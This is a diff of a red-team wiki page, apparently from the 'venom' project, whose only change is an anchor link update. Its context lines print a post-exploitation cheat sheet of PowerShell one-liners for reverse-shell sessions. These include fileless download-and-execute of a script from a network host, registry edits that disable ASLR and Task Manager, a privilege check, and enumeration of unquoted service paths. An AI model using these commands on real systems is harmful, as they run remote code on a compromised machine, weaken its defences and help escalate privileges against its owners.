@@ -35,7 +35,7 @@
 **(\*\*)** Requires files manual download from target host.<br />
 **(\*\*\*)** Requires administrator privileges on rev tcp shell<br />
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
 ### :octocat: Host-NetWork
@@ -49,7 +49,7 @@
 |iex(iwr("http://192.168.1.72/webserver.ps1"))|download cmdlet to target machine and exec (fileless)|
 |iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1|download cmdlet to target machine|
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
 ### :octocat: Host-FileSystem
@@ -64,7 +64,7 @@
 |Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force|Disable ASLR|
 |cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f|Disable Task Manager|
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
 ### :octocat: Host-Credentials
@@ -74,7 +74,7 @@
 |$IsClientAdmin = [bool](([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($IsClientAdmin){echo "Running under Administrator Privileges"}Else{write-host "Running under UserLand Privileges"}|Check shell privileges|
 |gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode\|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*"'} \| select PathName,DisplayName,Name|List Remote-Host Unquoted Service Paths.|
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
 ### :octocat: Auxiliary-Modules
@@ -89,7 +89,7 @@
 
 **(\*\*)** Requires files manual download from target host.<br />
 
-**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#description)**<br />
+**[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
 ## :octocat: SSA RedTeam @2020
